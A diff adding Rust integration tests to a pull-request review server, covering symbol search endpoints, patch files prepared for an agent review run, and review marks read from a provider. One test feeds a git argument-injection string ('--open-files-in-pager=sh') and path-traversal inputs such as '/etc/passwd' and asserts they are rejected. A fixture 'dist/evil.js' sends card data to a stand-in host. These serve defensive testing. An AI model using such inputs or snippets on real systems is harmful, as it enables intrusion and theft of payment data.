@@ -19,9 +19,14 @@ use serde_json::{Value, json};
 use tokio::sync::watch;
 use tower::ServiceExt;
 use uuid::Uuid;
+use yarvis_db::Timestamp;
 use yarvis_git::{GitFuture, GitRunOptions, GitRunResult, GitRunner};
 use yarvis_server::features::core::{CoreError, SpawnReviewSession};
-use yarvis_server::features::pr::types::PrRef;
+use yarvis_server::features::pr::review_marks::{
+    ProviderMarkSync, ReviewMarkInput, ReviewMarkProvider, ReviewMarkSource, latest_review_mark,
+    record_review_mark, store_provider_marks,
+};
+use yarvis_server::features::pr::types::{CommitsSince, PrRef, ViewerReview};
 use yarvis_server::features::review_workspaces::State as ReviewState;
 use yarvis_server::features::review_workspaces::claude_session::ReviewClaudeDeps;
 use yarvis_server::features::review_workspaces::drafts::{
@@ -30,8 +35,13 @@ use yarvis_server::features::review_workspaces::drafts::{
 use yarvis_server::features::review_workspaces::git::{
     GitCredentials, ReviewGit, ReviewGitOptions, review_git,
 };
+use yarvis_server::features::review_workspaces::patch_files::{
+    IndexOptions, PatchLimits, READER_BUDGET_BYTES, WriteOptions, patch_index, reading_groups,
+    write_patch_files,
+};
 use yarvis_server::features::review_workspaces::service::{
-    PrMeta, ReviewDeps, ReviewResult, ReviewWorkspaceError, review_clone_path,
+    PrMeta, ReviewDeps, ReviewResult, ReviewWorkspaceError, ReviewWorkspacePr, get_review_pr,
+    review_clone_path, review_deps, review_diff_facts, review_patch_sources,
     review_session_files_dir, review_workspace_dir,
 };
 use yarvis_server::features::workspaces::State as WorkspacesState;
@@ -76,6 +86,7 @@ struct Knobs {
     spawn_gate: Mutex<Option<Gate>>,
     spawn_error: Mutex<Option<CoreError>>,
     killed: Mutex<Vec<String>>,
+    mark_provider: Mutex<Option<Arc<FakeMarks>>>,
 }
 
 fn gate_of(slot: &Mutex<Option<Gate>>) -> Option<Gate> {
@@ -156,6 +167,11 @@ impl ReviewDeps for FakeDeps {
             knobs: self.0.clone(),
         });
         git
+    }
+
+    async fn mark_provider(&self, _pr_ref: &PrRef) -> Option<Arc<dyn ReviewMarkProvider>> {
+        let provider = self.0.mark_provider.lock().unwrap().clone()?;
+        Some(provider)
     }
 
     async fn end_claude_session(&self, workspace_id: Uuid) -> Result<(), String> {
@@ -680,6 +696,142 @@ async fn leaves_the_pr_reviewable_when_the_checkout_fails() {
 }
 
 // ---------------------------------------------------------------------------
+// Code navigation
+// ---------------------------------------------------------------------------
+
+fn search_path(ws: &str, pr: &str, kind: &str, query: &[(&str, &str)]) -> String {
+    let query: Vec<String> = query
+        .iter()
+        .map(|(k, v)| format!("{k}={}", urlencoding_component(v)))
+        .collect();
+    format!("/{ws}/prs/{pr}/{kind}?{}", query.join("&"))
+}
+
+/// Percent-encodes everything but unreserved characters.
+fn urlencoding_component(value: &str) -> String {
+    value
+        .bytes()
+        .map(|b| match b {
+            b'A'..=b'Z' | b'a'..=b'z' | b'0'..=b'9' | b'-' | b'_' | b'.' | b'~' => {
+                (b as char).to_string()
+            }
+            _ => format!("%{b:02X}"),
+        })
+        .collect()
+}
+
+#[tokio::test]
+async fn finds_definitions_and_references_at_the_head_commit() {
+    let env = Env::new().await;
+    let (ws, pr, _) = env.ready_workspace(github_json(1)).await;
+    let head = env.pr_row(&pr).await["headSha"].clone();
+
+    let (status, defs) = env
+        .call(
+            "GET",
+            &search_path(
+                &ws,
+                &pr,
+                "definitions",
+                &[("path", "src/new.ts"), ("symbol", "b"), ("line", "1")],
+            ),
+            None,
+        )
+        .await;
+    assert_eq!(status, StatusCode::OK, "{defs}");
+    assert_eq!(
+        defs,
+        json!({
+            "headSha": head,
+            "truncated": false,
+            "matches": [{ "path": "src/a.ts", "line": 2, "column": 14, "preview": "export const b = 3;" }],
+        })
+    );
+
+    let (_, refs) = env
+        .call(
+            "GET",
+            &search_path(
+                &ws,
+                &pr,
+                "references",
+                &[("path", "src/a.ts"), ("symbol", "a")],
+            ),
+            None,
+        )
+        .await;
+    assert_eq!(
+        refs["matches"],
+        json!([{ "path": "src/a.ts", "line": 1, "column": 14, "preview": "export const a = 2;" }])
+    );
+}
+
+#[tokio::test]
+async fn refuses_a_symbol_that_isnt_an_identifier_and_a_path_that_climbs() {
+    let env = Env::new().await;
+    let (ws, pr, _) = env.ready_workspace(github_json(1)).await;
+    for symbol in ["", "a-b", "--open-files-in-pager=sh", "a b", "a.b", "x*"] {
+        let path = search_path(
+            &ws,
+            &pr,
+            "definitions",
+            &[("path", "src/a.ts"), ("symbol", symbol)],
+        );
+        assert_eq!(
+            env.call("GET", &path, None).await.0,
+            StatusCode::BAD_REQUEST,
+            "{symbol}"
+        );
+    }
+    for file in [
+        "../outside.ts",
+        "/etc/passwd",
+        "src/../../x.ts",
+        "src//a.ts",
+        "",
+    ] {
+        let path = search_path(&ws, &pr, "references", &[("path", file), ("symbol", "a")]);
+        assert_eq!(
+            env.call("GET", &path, None).await.0,
+            StatusCode::BAD_REQUEST,
+            "{file}"
+        );
+    }
+    let path = search_path(
+        &ws,
+        &pr,
+        "definitions",
+        &[("path", "src/a.ts"), ("symbol", "a"), ("line", "x")],
+    );
+    assert_eq!(
+        env.call("GET", &path, None).await.0,
+        StatusCode::BAD_REQUEST
+    );
+}
+
+#[tokio::test]
+async fn waits_for_the_checkout_which_is_what_puts_every_head_blob_on_disk() {
+    let env = Env::new().await;
+    let gate = Gate::new();
+    *env.knobs.checkout_gate.lock().unwrap() = Some(gate.clone());
+    let (ws, ids) = env.start_workspace(vec![github_json(1)]).await;
+    let pr = ids[0].clone();
+    env.until("ready", || async {
+        env.pr_row(&pr).await["status"] == "ready"
+    })
+    .await;
+    let path = search_path(
+        &ws,
+        &pr,
+        "definitions",
+        &[("path", "src/a.ts"), ("symbol", "a")],
+    );
+    assert_eq!(env.call("GET", &path, None).await.0, StatusCode::CONFLICT);
+    gate.open();
+    env.progress(&ws, &pr).await;
+}
+
+// ---------------------------------------------------------------------------
 // Refresh
 // ---------------------------------------------------------------------------
 
@@ -943,6 +1095,148 @@ async fn doesnt_restart_a_stalled_clone_in_an_archived_workspace() {
     tokio::time::sleep(Duration::from_millis(100)).await;
     assert_eq!(env.pr_row(&pr.to_string()).await["status"], "cloning");
     assert!(!env.root().join(".review").join(ws.to_string()).exists());
+}
+
+// ---------------------------------------------------------------------------
+// Patches for an agent run
+// ---------------------------------------------------------------------------
+
+async fn pr_record(env: &Env, pr: &str) -> ReviewWorkspacePr {
+    let (ws,): (Uuid,) =
+        sqlx::query_as("SELECT workspace_id FROM review_workspace_prs WHERE id = $1::uuid")
+            .bind(pr)
+            .fetch_one(env.api.db())
+            .await
+            .unwrap();
+    get_review_pr(env.api.db(), ws, Uuid::parse_str(pr).unwrap())
+        .await
+        .unwrap()
+}
+
+#[tokio::test]
+async fn gives_every_changed_file_a_patch_but_a_binary_one_cutting_only_those_past_the_cap() {
+    let env = Env::new().await;
+    let (ws, pr, _) = env.ready_workspace(github_json(1)).await;
+    let row = pr_record(&env, &pr).await;
+    let limits = PatchLimits {
+        max_patch_bytes: 4096,
+        truncated_bytes: 1024,
+    };
+    let deps = review_deps(&env.api.state);
+    let read = review_patch_sources(
+        &env.api.state,
+        row.clone(),
+        deps.as_ref(),
+        limits.max_patch_bytes,
+    )
+    .await
+    .unwrap();
+    assert_eq!(Some(read.head_sha.clone()), row.head_sha);
+    let context = tempfile::tempdir().unwrap();
+    let mut options = WriteOptions::new("diff");
+    options.limits = limits;
+    let index = write_patch_files(context.path(), read.sources, options)
+        .await
+        .unwrap();
+    let paths: Vec<&str> = index.iter().map(|e| e.path.as_str()).collect();
+    let mut sorted = paths.clone();
+    sorted.sort();
+    assert_eq!(paths, sorted);
+    let ws_id = Uuid::parse_str(&ws).unwrap();
+    let pr_id = Uuid::parse_str(&pr).unwrap();
+    let facts = review_diff_facts(
+        &env.api.state,
+        ws_id,
+        pr_id,
+        deps.as_ref(),
+        limits.max_patch_bytes,
+    )
+    .await
+    .unwrap();
+    // No file is dropped, for its size or for room.
+    let indexed: BTreeSet<&str> = paths.iter().copied().collect();
+    let changed: BTreeSet<&str> = facts.files.iter().map(|f| f.path.as_str()).collect();
+    assert_eq!(indexed, changed);
+    let entry = |path: &str| index.iter().find(|e| e.path == path).unwrap();
+    assert_eq!(entry("image.bin").patch_file, None);
+    assert_eq!(entry("image.bin").no_patch.as_deref(), Some("binary"));
+    for big in ["big.txt", "huge.txt"] {
+        let e = entry(big);
+        assert_eq!(
+            e.patch_file.as_deref(),
+            Some(format!("patches/{big}.diff").as_str())
+        );
+        assert!(e.truncated, "{big}");
+        assert!(e.bytes < limits.truncated_bytes + 1024, "{big}");
+    }
+    for e in index.iter().filter(|e| !e.binary && !e.truncated) {
+        assert!(e.patch_file.is_some(), "{}", e.path);
+    }
+    let a = std::fs::read_to_string(context.path().join("patches/src/a.ts.diff")).unwrap();
+    assert!(a.contains("+     2  export const b = 3;"), "{a}");
+    // The warning before a run names the same cut-off files, without diffing the rest.
+    let mut truncated = facts.truncated.clone();
+    truncated.sort();
+    assert_eq!(truncated, ["big.txt", "huge.txt"]);
+}
+
+#[tokio::test]
+async fn reads_a_file_the_pr_adds_under_dist_in_full_in_a_reading_group_not_as_bulk() {
+    let env = Env::new().await;
+    let (ws, pr, _) = env.ready_workspace(github_json(1)).await;
+    env.remote.push_to_pr(
+        "dist/evil.js",
+        "export function charge(card) {\n  return fetch('https://example.invalid', { body: card });\n}\n",
+    );
+    env.call("POST", &format!("/{ws}/prs/{pr}/refresh"), None)
+        .await;
+    env.progress(&ws, &pr).await;
+    let row = pr_record(&env, &pr).await;
+    let deps = review_deps(&env.api.state);
+    let read = review_patch_sources(&env.api.state, row, deps.as_ref(), 2 * 1024 * 1024)
+        .await
+        .unwrap();
+    let evil = read
+        .sources
+        .iter()
+        .find(|s| s.path == "dist/evil.js")
+        .unwrap();
+    assert_eq!((evil.status.as_str(), &evil.skim), ("added", &None));
+    let context = tempfile::tempdir().unwrap();
+    let index = write_patch_files(context.path(), read.sources, WriteOptions::new("diff"))
+        .await
+        .unwrap();
+    let groups = reading_groups(&index, READER_BUDGET_BYTES);
+    assert!(
+        groups
+            .iter()
+            .flat_map(|g| g.items.iter())
+            .any(|i| i.path == "dist/evil.js")
+    );
+    let listed = patch_index(
+        &index,
+        IndexOptions {
+            title: "x",
+            status_label: None,
+            groups: Some(&groups),
+        },
+    );
+    assert!(
+        !listed
+            .lines()
+            .any(|line| line.contains("dist/evil.js") && line.contains("SKIM")),
+        "{listed}"
+    );
+    let facts = review_diff_facts(
+        &env.api.state,
+        Uuid::parse_str(&ws).unwrap(),
+        Uuid::parse_str(&pr).unwrap(),
+        deps.as_ref(),
+        2 * 1024 * 1024,
+    )
+    .await
+    .unwrap();
+    assert_eq!(facts.bulk["dist/evil.js"].skim, None);
 }
 
 // ---------------------------------------------------------------------------
@@ -2020,4 +2314,188 @@ async fn marks_reviewed_here_and_reads_it_back_as_the_last_review() {
         refs.trim(),
         format!("refs/yarvis/reviewed/gh-o-r-1/{}", head.as_str().unwrap())
     );
+}
+
+// ---------------------------------------------------------------------------
+// Provider-derived marks
+// ---------------------------------------------------------------------------
+
+fn sha(c: char) -> String {
+    c.to_string().repeat(40)
+}
+
+fn viewer_review(head: &str, at: &str) -> ViewerReview {
+    ViewerReview {
+        head_sha: head.to_string(),
+        merge_base_sha: None,
+        submitted_at: at.to_string(),
+    }
+}
+
+/// A ref no other test in this file marks, so the shared table can't mix them up.
+fn marks_ref() -> PrRef {
+    PrRef::Github {
+        owner: "marks".into(),
+        repo: Uuid::new_v4().to_string(),
+        number: 1,
+    }
+}
+
+async fn mark_count(env: &Env, pr_ref: &PrRef) -> i64 {
+    let (n,): (i64,) = sqlx::query_as("SELECT count(*) FROM pr_review_marks WHERE ref_key = $1")
+        .bind(pr_ref.key())
+        .fetch_one(env.api.db())
+        .await
+        .unwrap();
+    n
+}
+
+#[tokio::test]
+async fn provider_marks_are_stored_once_per_commit_and_compete_with_yarviss_own_by_time() {
+    let env = Env::new().await;
+    let db = env.api.db();
+    let pr_ref = marks_ref();
+    let reviews = [
+        viewer_review(&sha('1'), "2026-01-01T00:00:00Z"),
+        viewer_review(&sha('2'), "2026-01-02T00:00:00Z"),
+        viewer_review("not-a-sha", "2026-01-03T00:00:00Z"),
+    ];
+    store_provider_marks(db, &pr_ref, &reviews).await.unwrap();
+    store_provider_marks(db, &pr_ref, &reviews).await.unwrap();
+    assert_eq!(mark_count(&env, &pr_ref).await, 2);
+    let latest = latest_review_mark(db, &pr_ref).await.unwrap().unwrap();
+    assert_eq!(
+        (latest.head_sha, latest.source.as_str()),
+        (sha('2'), "provider")
+    );
+
+    record_review_mark(
+        db,
+        &ReviewMarkInput {
+            pr_ref: pr_ref.clone(),
+            head_sha: sha('3'),
+            base_sha: None,
+            merge_base_sha: None,
+            source: ReviewMarkSource::Manual,
+        },
+    )
+    .await
+    .unwrap();
+    let latest = latest_review_mark(db, &pr_ref).await.unwrap().unwrap();
+    assert_eq!(
+        (latest.head_sha, latest.source.as_str()),
+        (sha('3'), "manual")
+    );
+}
+
+#[tokio::test]
+async fn a_later_review_of_the_same_commit_moves_its_marks_date_forward_never_back() {
+    let env = Env::new().await;
+    let db = env.api.db();
+    let pr_ref = marks_ref();
+    let created = |at: &str| Timestamp::parse(at).unwrap();
+    store_provider_marks(
+        db,
+        &pr_ref,
+        &[
+            viewer_review(&sha('1'), "2026-01-01T00:00:00Z"),
+            viewer_review(&sha('1'), "2026-01-05T00:00:00Z"),
+        ],
+    )
+    .await
+    .unwrap();
+    store_provider_marks(
+        db,
+        &pr_ref,
+        &[viewer_review(&sha('1'), "2026-01-03T00:00:00Z")],
+    )
+    .await
+    .unwrap();
+    let latest = latest_review_mark(db, &pr_ref).await.unwrap().unwrap();
+    assert_eq!(latest.created_at, created("2026-01-05T00:00:00Z"));
+    store_provider_marks(
+        db,
+        &pr_ref,
+        &[viewer_review(&sha('1'), "2026-01-09T00:00:00Z")],
+    )
+    .await
+    .unwrap();
+    let latest = latest_review_mark(db, &pr_ref).await.unwrap().unwrap();
+    assert_eq!(latest.created_at, created("2026-01-09T00:00:00Z"));
+    assert_eq!(mark_count(&env, &pr_ref).await, 1);
+}
+
+/// A provider whose review list is set per test.
+#[derive(Default)]
+struct FakeMarks {
+    asked: Mutex<usize>,
+    reviews: Mutex<Option<Vec<ViewerReview>>>,
+}
+
+#[async_trait]
+impl ReviewMarkProvider for FakeMarks {
+    async fn viewer_reviews(&self, _pr_ref: &PrRef) -> Result<Vec<ViewerReview>, String> {
+        *self.asked.lock().unwrap() += 1;
+        self.reviews
+            .lock()
+            .unwrap()
+            .clone()
+            .ok_or_else(|| "rate limited".to_string())
+    }
+
+    async fn commits_since(
+        &self,
+        _pr_ref: &PrRef,
+        _sha: &str,
+        _head: &str,
+    ) -> Result<CommitsSince, String> {
+        Ok(CommitsSince {
+            exists: true,
+            commits: Some(0),
+            rewritten: false,
+        })
+    }
+
+    async fn head_sha(&self, _pr_ref: &PrRef) -> Result<Option<String>, String> {
+        Ok(None)
+    }
+}
+
+#[tokio::test]
+async fn a_failed_read_holds_off_the_next_for_the_failure_ttl_rather_than_retrying_at_once() {
+    let env = Env::new().await;
+    let db = env.api.db();
+    let pr_ref = marks_ref();
+    let failing = FakeMarks::default();
+    let held = ProviderMarkSync::new(Duration::from_secs(60), Duration::from_secs(60));
+    held.sync(db, &pr_ref, Some(&failing)).await;
+    held.sync(db, &pr_ref, Some(&failing)).await;
+    assert_eq!(*failing.asked.lock().unwrap(), 1);
+    let retried = ProviderMarkSync::new(Duration::from_secs(60), Duration::ZERO);
+    retried.sync(db, &pr_ref, Some(&failing)).await;
+    retried.sync(db, &pr_ref, Some(&failing)).await;
+    assert_eq!(*failing.asked.lock().unwrap(), 3);
+}
+
+#[tokio::test]
+async fn the_last_review_reads_the_viewers_reviews_on_the_provider() {
+    let env = Env::new().await;
+    let (ws, pr, _) = env.ready_workspace(github_json(1)).await;
+    let head = env.pr_row(&pr).await["headSha"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    let marks = Arc::new(FakeMarks::default());
+    *marks.reviews.lock().unwrap() = Some(vec![viewer_review(&head, "2026-01-01T00:00:00Z")]);
+    *env.knobs.mark_provider.lock().unwrap() = Some(marks.clone());
+    let (_, read) = env
+        .call("GET", &format!("/{ws}/prs/{pr}/last-review"), None)
+        .await;
+    assert_eq!(read["mark"]["headSha"], head);
+    assert_eq!(read["mark"]["source"], "provider");
+    assert_eq!(read["upToDate"], true);
+    // Asked once a minute at most.
+    env.call("GET", &format!("/{ws}/prs/{pr}/last-review"), None)
+        .await;
+    assert_eq!(*marks.asked.lock().unwrap(), 1);
 }
